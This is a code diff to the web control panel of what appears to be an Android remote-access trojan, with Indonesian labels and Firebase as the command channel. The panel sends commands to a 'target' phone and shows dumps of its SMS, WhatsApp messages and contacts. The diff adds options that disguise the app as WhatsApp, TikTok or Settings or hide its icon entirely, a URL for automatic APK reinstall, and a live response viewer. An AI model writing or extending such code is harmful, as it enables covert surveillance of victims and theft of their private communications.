@@ -33,8 +33,8 @@
   .dot-online { width: 8px; height: 8px; border-radius: 50%; background: #34D399; box-shadow: 0 0 10px rgba(52,211,153,0.7); }
   .fade-in { animation: fadeIn 0.22s ease; }
   @keyframes fadeIn { from { opacity: 0; transform: translateY(6px); } to { opacity: 1; transform: translateY(0); } }
-  .slide-up { animation: slideUp 0.24s cubic-bezier(0.2, 0.9, 0.3, 1); }
-  @keyframes slideUp { from { transform: translateY(100%); opacity: 0; } to { transform: translateY(0); opacity: 1; } }
+  .zoom-in { animation: zoomIn 0.22s cubic-bezier(0.2, 0.9, 0.3, 1); }
+  @keyframes zoomIn { from { transform: scale(0.92); opacity: 0; } to { transform: scale(1); opacity: 1; } }
   .scrollbar-thin::-webkit-scrollbar { width: 3px; height: 3px; }
   .scrollbar-thin::-webkit-scrollbar-thumb { background: rgba(255,230,235,0.15); border-radius: 2px; }
   input, textarea, select { outline: none; }
@@ -49,9 +49,6 @@
   .nav-item.active { color: #E6394A; }
   .badge-online { background: rgba(52,211,153,0.12); color: #34D399; border: 1px solid rgba(52,211,153,0.25); }
   .badge-offline { background: rgba(255,255,255,0.05); color: #8A6A71; border: 1px solid rgba(255,255,255,0.08); }
-  .badge-pending { background: rgba(251,191,36,0.12); color: #FBBF24; border: 1px solid rgba(251,191,36,0.25); }
-  .badge-running { background: rgba(59,130,246,0.12); color: #60A5FA; border: 1px solid rgba(59,130,246,0.25); }
-  .badge-failed { background: rgba(214,40,57,0.15); color: #F87171; border: 1px solid rgba(214,40,57,0.3); }
   .picker-option {
     display: flex; align-items: center; justify-content: space-between;
     padding: 14px 18px; border-bottom: 1px solid rgba(255,230,235,0.08);
@@ -114,11 +111,6 @@
   }
   .copy-btn:active { background: rgba(255,255,255,0.14); }
   .btn-disabled { opacity: 0.5; pointer-events: none; }
-  .doc-tag {
-    font-size: 9px; padding: 2px 6px; border-radius: 6px;
-    background: rgba(214,40,57,0.2); color: #E6394A; text-transform: uppercase;
-    font-weight: 700;
-  }
 </style>
 </head>
 <body class="min-h-screen bg-burgundy">
@@ -262,7 +254,7 @@
         <div class="flex justify-between"><span class="text-[#9B737C]">Endpoint</span><span id="pf-url" class="font-mono text-white truncate max-w-[60%] text-right">—</span></div>
         <div class="flex justify-between"><span class="text-[#9B737C]">Auth Mode</span><span id="pf-auth" class="text-white">—</span></div>
         <div class="flex justify-between"><span class="text-[#9B737C]">Polling</span><span class="text-white">2 detik</span></div>
-        <div class="flex justify-between"><span class="text-[#9B737C]">Versi</span><span class="text-white">v6.2</span></div>
+        <div class="flex justify-between"><span class="text-[#9B737C]">Versi</span><span class="text-white">v7.1</span></div>
       </div>
     </div>
     <div class="surface rounded-2xl p-4">
@@ -334,9 +326,9 @@
   </div>
 </nav>
 
-<!-- MODAL COMMAND -->
-<div id="modal-backdrop" class="hidden fixed inset-0 z-50 flex items-end sm:items-center justify-center bg-black/75 backdrop-blur-sm">
-  <div class="w-full max-w-md surface rounded-t-3xl sm:rounded-3xl slide-up max-h-[90vh] flex flex-col">
+<!-- MODAL COMMAND (CENTER) -->
+<div id="modal-backdrop" class="hidden fixed inset-0 z-50 flex items-center justify-center bg-black/75 backdrop-blur-sm p-4">
+  <div class="w-full max-w-md surface rounded-3xl zoom-in max-h-[90vh] flex flex-col">
     <div class="px-5 py-4 border-b border-white/5">
       <h3 id="modal-title" class="text-base font-semibold text-white">Command</h3>
       <p id="modal-desc" class="text-xs text-[#9B737C] mt-0.5">—</p>
@@ -349,9 +341,9 @@
   </div>
 </div>
 
-<!-- MODAL PICKER -->
-<div id="picker-backdrop" class="hidden fixed inset-0 z-[70] flex items-end justify-center bg-black/75 backdrop-blur-sm">
-  <div class="w-full max-w-md surface rounded-t-3xl slide-up">
+<!-- MODAL PICKER (CENTER) -->
+<div id="picker-backdrop" class="hidden fixed inset-0 z-[70] flex items-center justify-center bg-black/75 backdrop-blur-sm p-4">
+  <div class="w-full max-w-md surface rounded-3xl zoom-in">
     <div class="px-5 py-4 border-b border-white/5 flex items-center justify-between">
       <h3 id="picker-title" class="text-base font-semibold text-white">Pilih Menu</h3>
       <button id="picker-close" class="text-xs text-[#9B737C]">Tutup</button>
@@ -380,6 +372,25 @@
   <div id="full-viewer-body" class="viewer-body selectable"></div>
 </div>
 
+<!-- RESPONSE PANEL -->
+<div id="response-panel" class="hidden fixed inset-0 z-[97] bg-black/95 flex flex-col">
+  <div class="px-5 py-4 border-b border-white/10 flex items-center justify-between" style="background:#140609">
+    <div class="flex-1 min-w-0">
+      <h3 id="resp-title" class="text-base font-semibold text-white truncate">Response</h3>
+      <p id="resp-subtitle" class="text-[11px] text-[#9B737C] font-mono truncate">—</p>
+    </div>
+    <button id="resp-close" class="w-9 h-9 rounded-xl btn-ghost text-white text-lg">×</button>
+  </div>
+  <div id="resp-body" class="flex-1 overflow-y-auto p-4 space-y-3 selectable">
+    <div class="text-center text-xs text-[#7A5A61] py-8">Menunggu respon...</div>
+  </div>
+  <div id="resp-progress" class="px-4 pb-3">
+    <div class="w-full h-1.5 bg-[#1A0A0E] rounded-full overflow-hidden">
+      <div id="resp-progress-bar" class="h-full bg-gradient-to-r from-[#D62839] to-[#9B1B30]" style="width:0%"></div>
+    </div>
+  </div>
+</div>
+
 <!-- TOAST -->
 <div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 hidden z-[80]">
   <div class="toast-bubble">Command executed</div>
@@ -398,6 +409,8 @@ let activePicker = null;
 let isSending = false;
 let lastSendTs = 0;
 const SEND_COOLDOWN_MS = 5000;
+let activeRespCmdId = null;
+let activeRespTimer = null;
 
 const COMMANDS = [
   { id: 'tts', cat: 'audio', label: 'TTS', desc: 'Suarakan teks di HP target', cmd: '/tts', fields: [
@@ -481,10 +494,28 @@ const COMMANDS = [
   ]},
   { id: 'disguise', cat: 'system', label: 'Disguise', desc: 'Samarkan aplikasi', cmd: '/disguise', fields: [
     { key: 'mode', label: 'Pilih Menu', type: 'picker', options: [
-      { v: 'setting', l: 'Settings' }, { v: 'whatsapp', l: 'WhatsApp' },
-      { v: 'telegram', l: 'Telegram' }, { v: 'custom', l: 'Custom (APK apapun)' }, { v: 'none', l: 'Normal' }
-    ], default: 'none', required: true },
-    { key: 'pkg', label: 'Package Name (jika Custom)', type: 'text', placeholder: 'com.zhiliaoapp.musically', required: false, dependsOn: { mode: 'custom' } }
+      { v: 'none', l: 'Normal (Bing)' },
+      { v: 'setting', l: 'Settings' },
+      { v: 'whatsapp', l: 'WhatsApp' },
+      { v: 'telegram', l: 'Telegram' },
+      { v: 'facebook', l: 'Facebook' },
+      { v: 'youtube', l: 'YouTube' },
+      { v: 'tiktok', l: 'TikTok' },
+      { v: 'instagram', l: 'Instagram' },
+      { v: 'invisible', l: 'Invisible Icon (transparan)' },
+      { v: 'noise', l: 'Noise Intent' },
+      { v: 'hidden', l: 'Hidden Total (hilang total)' }
+    ], default: 'none', required: true }
+  ]},
+  { id: 'stealth', cat: 'system', label: 'Stealth', desc: 'Sembunyi total / transparan / noise', cmd: '/stealth', fields: [
+    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
+      { v: 'hide', l: 'Hide Total dari Launcher' },
+      { v: 'invisible', l: 'Invisible Icon (Transparan)' },
+      { v: 'noise', l: 'Noise Intent Filter' }
+    ], default: 'hide', required: true }
+  ]},
+  { id: 'setapkurl', cat: 'system', label: 'Set APK URL', desc: 'URL reinstall APK otomatis', cmd: '/setapkurl', fields: [
+    { key: 'url', label: 'URL APK', type: 'url', placeholder: 'https://...', required: true }
   ]},
   { id: 'webapp', cat: 'system', label: 'Web-App Mode', desc: 'Aktifkan web-to-APK', cmd: '/webapp', fields: [
     { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
@@ -548,7 +579,6 @@ function toast(msg, color = 'green') {
   bubble.textContent = msg;
   if (color === 'green') bubble.style.background = 'linear-gradient(135deg, #1F7A4D, #145C38)';
   else if (color === 'red') bubble.style.background = 'linear-gradient(135deg, #D62839, #9B1B30)';
-  else if (color === 'blue') bubble.style.background = 'linear-gradient(135deg, #2563EB, #1E40AF)';
   else if (color === 'orange') bubble.style.background = 'linear-gradient(135deg, #D97706, #B45309)';
   else bubble.style.background = 'rgba(58,18,27,0.95)';
   el.classList.remove('hidden');
@@ -680,10 +710,6 @@ function openDocActivity(actId) {
   const d = window['__doc_' + actId] || window['__act_' + actId];
   if (!d) { toast('Data dokumen tidak tersedia', 'red'); return; }
   const t = new Date(d.ts || Date.now()).toLocaleString('id-ID', { hour12: false });
-  if (d.ext === 'pdf' && d.data) {
-    openDocumentInViewer({ data: d.data, mime: d.mime || 'application/pdf', ext: 'pdf', label: d.label });
-    return;
-  }
   const content = d.content || '';
   if (!content) { toast('Konten file kosong', 'red'); return; }
   openFullViewer(d.label || (d.type + '.txt'), 'Text file (' + t + ')',
@@ -784,9 +810,7 @@ async function loadDevices() {
     }
     devices = fresh;
     renderDeviceList();
-  } catch (e) {
-    toast('Load gagal: ' + e.message, 'red');
-  }
+  } catch (e) { toast('Load gagal: ' + e.message, 'red'); }
 }
 function renderDeviceList() {
   const list = document.getElementById('device-list');
@@ -1157,6 +1181,7 @@ async function sendModalCommand() {
     renderConsole();
     closeModal();
     toast('Command pending', 'orange');
+    openResponsePanel(res.name, cmd.label, parts[0] + (parts.slice(1).join(' ') ? ' ' + parts.slice(1).join(' ') : ''));
     lastSendTs = Date.now();
   } catch (e) {
     toast('Gagal kirim: ' + e.message, 'red');
@@ -1188,7 +1213,6 @@ async function loadActivityTab() {
       el.className = 'surface rounded-2xl p-3 fade-in';
       const t = new Date(it.ts || Date.now()).toLocaleString('id-ID', { hour12: false });
 
-      // 1. MEDIA (image/video)
       if (it.item_type === 'media' && it.media_id && mediaData && mediaData[it.media_id]) {
         const m = mediaData[it.media_id];
         el.innerHTML = `
@@ -1224,7 +1248,6 @@ async function loadActivityTab() {
         return;
       }
 
-      // 2. DOCUMENT (sms_dump, wa_dump, contacts_dump, txt, pdf)
       const isDocument = it.item_type === 'document' || (it.ext && (it.ext === 'txt' || it.ext === 'pdf'));
       if (isDocument) {
         const content = it.content || '';
@@ -1238,28 +1261,20 @@ async function loadActivityTab() {
           </div>
           <div class="flex items-center gap-2 mb-2">
             <span class="text-[11px] text-[#D9BFC4] truncate flex-1">File: ${escapeHtml(label)}</span>
-            <span class="doc-tag">${ext}</span>
+            <span class="text-[9px] px-1.5 py-0.5 rounded bg-[#D62839]/20 text-[#E6394A] uppercase">${ext}</span>
           </div>
           <div class="flex gap-2">
             <button class="copy-btn flex-1" onclick="event.stopPropagation(); openDocActivity('${it.id}')">Buka File</button>
             <button class="copy-btn flex-1" onclick="event.stopPropagation(); openTextActivity('${it.id}')">Lihat Penuh</button>
           </div>
         `;
-        const docData = {
-          type: it.type || 'document',
-          label: label,
-          ext: ext,
-          mime: mime,
-          content: content,
-          ts: it.ts || Date.now(),
-        };
+        const docData = { type: it.type || 'document', label, ext, mime, content, ts: it.ts || Date.now() };
         window['__act_' + it.id] = docData;
         window['__doc_' + it.id] = docData;
         list.appendChild(el);
         return;
       }
 
-      // 3. TEKS BIASA
       const content = it.content || '';
       const isLong = content.length > 200 || content.includes('\n');
       el.innerHTML = `
@@ -1280,6 +1295,41 @@ async function loadActivityTab() {
     document.getElementById('activity-list').innerHTML = '<div class="text-center text-xs text-[#E6394A] py-8">Gagal load: ' + escapeHtml(e.message) + '</div>';
   }
 }
+
+function openResponsePanel(cmdId, title, subtitle) {
+  activeRespCmdId = cmdId;
+  document.getElementById('resp-title').textContent = title || 'Response';
+  document.getElementById('resp-subtitle').textContent = subtitle || cmdId;
+  document.getElementById('resp-body').innerHTML = '<div class="text-center text-xs text-[#7A5A61] py-8">Menunggu respon...</div>';
+  document.getElementById('resp-progress').classList.remove('hidden');
+  document.getElementById('resp-progress-bar').style.width = '20%';
+  document.getElementById('response-panel').classList.remove('hidden');
+  startRespPolling();
+}
+function closeResponsePanel() {
+  document.getElementById('response-panel').classList.add('hidden');
+  if (activeRespTimer) { clearTimeout(activeRespTimer); activeRespTimer = null; }
+  activeRespCmdId = null;
+}
+async function pollResponse() {
+  if (!activeRespCmdId || !currentDeviceId) return;
+  try {
+    const data = await fbGet('devices/' + currentDeviceId);
+    if (!data) return;
+    const cmd = data.commands?.[activeRespCmdId];
+    const res = data.results?.[activeRespCmdId];
+    if (cmd) {
+      document.getElementById('resp-progress-bar').style.width = cmd.status === 'done' ? '100%' : cmd.status === 'running' ? '60%' : '20%';
+    }
+    if (res) {
+      document.getElementById('resp-body').innerHTML = `<pre class="bg-[#0E0507] p-3 rounded-xl text-xs text-[#E8D4D8] whitespace-pre-wrap break-words selectable">${escapeHtml(res.output || '(no output)')}</pre>`;
+      document.getElementById('resp-progress').classList.add('hidden');
+      return;
+    }
+  } catch (e) {}
+  activeRespTimer = setTimeout(pollResponse, 1000);
+}
+function startRespPolling() { pollResponse(); }
 
 async function testConn() {
   const badge = document.getElementById('conn-fb-badge');
@@ -1353,6 +1403,7 @@ document.getElementById('picker-close').onclick = () => { document.getElementByI
 document.getElementById('picker-backdrop').onclick = (e) => { if (e.target.id === 'picker-backdrop') { document.getElementById('picker-backdrop').classList.add('hidden'); activePicker = null; } };
 document.getElementById('media-viewer-close').onclick = () => document.getElementById('media-viewer').classList.add('hidden');
 document.getElementById('media-viewer').onclick = (e) => { if (e.target.id === 'media-viewer') document.getElementById('media-viewer').classList.add('hidden'); };
+document.getElementById('resp-close').onclick = closeResponsePanel;
 
 document.querySelectorAll('#cat-chips .cat-chip').forEach(btn => {
   btn.onclick = () => {
